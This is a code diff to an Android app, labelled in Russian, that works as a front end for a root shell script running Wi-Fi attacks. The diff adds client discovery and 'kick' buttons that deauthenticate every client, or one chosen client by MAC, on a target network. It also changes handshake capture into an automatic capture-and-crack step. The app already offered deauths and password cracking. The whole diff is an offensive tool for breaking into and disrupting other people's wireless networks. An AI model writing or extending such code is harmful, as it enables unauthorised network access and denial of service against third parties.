@@ -16,7 +16,9 @@ import android.util.Log;
 public class MainActivity extends Activity {
     private TextView log;
     private Spinner spinner;
+    private Spinner clientSpinner;
     private final List<String[]> nets = new ArrayList<>();
+    private final List<String> clients = new ArrayList<>();
     private static final String SCRIPT = "/data/local/tmp/s10ctl.sh";
 
     @Override protected void onCreate(Bundle b) {
@@ -36,7 +38,7 @@ public class MainActivity extends Activity {
         LinearLayout row = new LinearLayout(this);
         row.setOrientation(LinearLayout.HORIZONTAL);
         Button cap = new Button(this);
-        cap.setText("2. Поймать рукопожатие");
+        cap.setText("2. Поймать и подобрать");
         Button deauth = new Button(this);
         deauth.setText("3. Деауты");
         row.addView(cap); row.addView(deauth);
@@ -45,6 +47,22 @@ public class MainActivity extends Activity {
         Button crack = new Button(this);
         crack.setText("4. Подобрать пароль");
         root.addView(crack);
+
+        Button findClients = new Button(this);
+        findClients.setText("5. Найти устройства в сети");
+        root.addView(findClients);
+
+        clientSpinner = new Spinner(this);
+        root.addView(clientSpinner);
+
+        LinearLayout row2 = new LinearLayout(this);
+        row2.setOrientation(LinearLayout.HORIZONTAL);
+        Button kickAll = new Button(this);
+        kickAll.setText("6. Переподключить всех");
+        Button kickOne = new Button(this);
+        kickOne.setText("7. Переподключить это");
+        row2.addView(kickAll); row2.addView(kickOne);
+        root.addView(row2);
 
         log = new TextView(this);
         log.setTextColor(Color.WHITE);
@@ -61,12 +79,30 @@ public class MainActivity extends Activity {
         cap.setOnClickListener(v -> {
             String[] n = selected();
             if (n == null) { log.setText("Сначала выбери сеть"); return; }
-            runAsync("capture " + n[0] + " " + n[2] + " 90 /data/local/tmp/cap.pcap", 200, null);
+            runAsync("auto " + n[0] + " " + n[2] + " 60 /data/local/tmp/capauto.pcap", 900, null);
         });
         deauth.setOnClickListener(v -> {
             String[] n = selected();
             if (n == null) { log.setText("Сначала выбери сеть"); return; }
             runAsync("deauth " + n[0] + " 20", 90, null);
+        });
+        findClients.setOnClickListener(v -> {
+            String[] n = selected();
+            if (n == null) { log.setText("Сначала выбери сеть"); return; }
+            runAsync("clients " + n[0] + " " + n[2] + " 20", 120, this::fillClients);
+        });
+        kickAll.setOnClickListener(v -> {
+            String[] n = selected();
+            if (n == null) { log.setText("Сначала выбери сеть"); return; }
+            runAsync("kickall " + n[0] + " " + join(clients) + " 5", 150, null);
+        });
+        kickOne.setOnClickListener(v -> {
+            String[] n = selected();
+            if (n == null || clientSpinner == null || clientSpinner.getSelectedItemPosition() < 0) {
+                log.setText("Сначала найди устройства"); return;
+            }
+            String mac = clients.get(clientSpinner.getSelectedItemPosition());
+            runAsync("kick " + n[0] + " " + mac + " 10", 150, null);
         });
         crack.setOnClickListener(v -> {
             String[] n = selected();
@@ -78,6 +114,30 @@ public class MainActivity extends Activity {
     private String[] selected() {
         if (nets.isEmpty() || spinner.getSelectedItemPosition() < 0) return null;
         return nets.get(spinner.getSelectedItemPosition());
+    }
+
+    private String join(List<String> l) {
+        StringBuilder sb = new StringBuilder();
+        for (int i = 0; i < l.size(); i++) { if (i > 0) sb.append(','); sb.append(l.get(i)); }
+        if (sb.length() == 0) sb.append("none");
+        return sb.toString();
+    }
+
+    private void fillClients(String out) {
+        clients.clear();
+        List<String> labels = new ArrayList<>();
+        for (String line : out.split("\n")) {
+            String t = line.trim();
+            if (t.matches("[0-9a-fA-F]{2}(:[0-9a-fA-F]{2}){5}")) {
+                clients.add(t);
+                labels.add(t);
+            }
+        }
+        ArrayAdapter<String> ad = new ArrayAdapter<>(this,
+            android.R.layout.simple_spinner_item, labels);
+        ad.setDropDownViewResource(android.R.layout.simple_spinner_dropdown_item);
+        clientSpinner.setAdapter(ad);
+        if (clients.isEmpty()) log.setText("Устройства не найдены\n" + out);
     }
 
     private void fillNets(String out) {
